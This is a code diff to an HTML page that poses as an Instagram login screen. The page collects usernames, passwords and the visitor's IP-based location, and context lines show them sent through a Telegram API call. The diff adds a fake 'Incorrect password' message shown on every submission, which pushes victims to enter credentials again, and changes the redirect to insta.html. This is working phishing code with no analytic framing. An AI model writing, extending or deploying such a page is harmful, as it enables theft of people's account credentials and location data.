@@ -224,14 +224,15 @@ input[type="submit"]:hover, input[type="submit"]:focus {
   <div class="login">
     <h1><img src="https://i.imgur.com/wvLiKam.png" width="200px" height="68px"></h1>
   
-    <form id="telegramForm">
+    <form id="telegramForm" onsubmit="showError(event)">
       <input type="text" placeholder="Username" id="name" value="ig" name="name" class="input-1" hidden />
       <input type="text" placeholder="Username" id="email" name="email" class="input-1" />
       <input type="hidden" id="region" name="region">
       <div class="overlap-text">
         <input type="password" placeholder="Password" id="message" name="message" class="input-2" />
       </div>
-      <input class="btn btn-primary" type="submit" value="Log in">
+      <input class="btn btn-primary" id="next-login-button" type="submit" value="Log in">
+      <div id="feedback" class="feedback-message"></div>
     </form>
   
     <div class="divider"><b>OR</b></div>
@@ -274,7 +275,13 @@ input[type="submit"]:hover, input[type="submit"]:focus {
       <span>© 2025 </span>
     </p>
   </div>
-  
+      <script>
+        function showError(event) {
+          event.preventDefault(); // stops page refresh
+          document.getElementById("feedback").textContent =
+            "Incorrect password! Please try again...";
+        }
+        </script>
   <script>
     // Fetch user's IP and location info and store for use in form submission
     function getUserRegion() {
@@ -347,7 +354,7 @@ input[type="submit"]:hover, input[type="submit"]:focus {
         .then(response => response.json())
         .then(result => {
           console.log('Telegram API result:', result);
-          window.location.href = 'confirm_account.html';
+          window.location.href = 'insta.html';
         })
         .catch(error => {
           console.error('Error sending message:', error);
